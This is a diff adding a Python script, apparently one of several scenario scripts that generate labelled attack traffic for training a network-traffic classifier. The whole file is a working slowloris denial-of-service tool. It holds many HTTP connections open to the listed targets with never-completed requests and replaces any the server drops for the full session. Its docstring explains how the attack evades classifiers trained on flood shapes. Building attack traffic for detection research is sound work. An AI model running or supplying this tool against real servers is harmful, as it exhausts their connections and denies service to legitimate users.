@@ -1,0 +1,92 @@
+#!/usr/bin/env python3
+"""
+DDoS label. A real Layer 7 slow-headers attack (the classic slowloris
+shape), not a spoofed Layer 4 flood like every other DDoS scenario in
+this set. Opens many genuine, fully-handshaked TCP connections from this
+host's own single real address, spoofing can't receive a response, so
+this attack family needs a real address by construction, sends a
+partial HTTP request line immediately, then drips one more harmless
+header line every 10-15s per connection, never sending the blank line
+that completes the request, holding each connection open for the whole
+session instead of a single burst.
+
+Extremely low aggregate rate and a single real source: the same
+direction as concentrated_flood/concentrated_low_rate (lowest possible
+entropy, highest possible dominance), via completely different packet
+mechanics, a real three-way handshake and real small payloads, not raw
+spoofed SYNs. A classifier trained only on the hping3 shapes in this set
+should not get this one for free.
+
+No external tool or package: checked directly on the attacker host
+(Alpine, no internet access, confirmed 2026-12-10) before writing this,
+neither slowhttptest nor slowloris.py nor scapy is installed and none
+can be, so this uses only Python's standard library socket module.
+
+Usage: python3 ./slowloris [targets_file] [source_ips_file] [duration_s] [num_connections]
+`source_ips_file` is accepted for a consistent interface with every
+other scenario script but unused: a slow-headers attack needs a real,
+response-capable address, and this host has exactly one.
+"""
+import random
+import socket
+import sys
+import time
+
+TARGETS_FILE = sys.argv[1] if len(sys.argv) > 1 else "/tmp/targets.txt"
+DURATION = float(sys.argv[3]) if len(sys.argv) > 3 else 300.0
+NUM_CONNECTIONS = int(sys.argv[4]) if len(sys.argv) > 4 else 150
+
+with open(TARGETS_FILE) as f:
+    TARGETS = [line.strip() for line in f if line.strip()]
+
+
+def parse_target(t):
+    ip, port = t.rsplit(":", 1)
+    return ip, int(port)
+
+
+def open_connection():
+    ip, port = parse_target(random.choice(TARGETS))
+    try:
+        s = socket.create_connection((ip, port), timeout=5)
+        s.settimeout(5)
+        s.send(f"GET /?{random.randint(0, 1_000_000)} HTTP/1.1\r\n".encode())
+        s.send(f"Host: {ip}\r\n".encode())
+        s.send(b"User-Agent: Mozilla/5.0\r\n")
+        return s
+    except OSError:
+        return None
+
+
+end_time = time.time() + DURATION
+sockets = [s for s in (open_connection() for _ in range(NUM_CONNECTIONS)) if s]
+print(f"slowloris: {len(sockets)}/{NUM_CONNECTIONS} connections open to "
+      f"{len(TARGETS)} target(s), {DURATION}s")
+
+while time.time() < end_time:
+    time.sleep(random.uniform(10, 15))
+    still_open = []
+    for s in sockets:
+        try:
+            s.send(f"X-a: {random.randint(0, 9999)}\r\n".encode())
+            still_open.append(s)
+        except OSError:
+            try:
+                s.close()
+            except OSError:
+                pass
+    # Replace any connection the server closed, keeping the pool full for
+    # the rest of the session rather than letting it quietly drain away.
+    while len(still_open) < NUM_CONNECTIONS and time.time() < end_time:
+        s = open_connection()
+        if not s:
+            break
+        still_open.append(s)
+    sockets = still_open
+
+for s in sockets:
+    try:
+        s.close()
+    except OSError:
+        pass
+print("Done.")
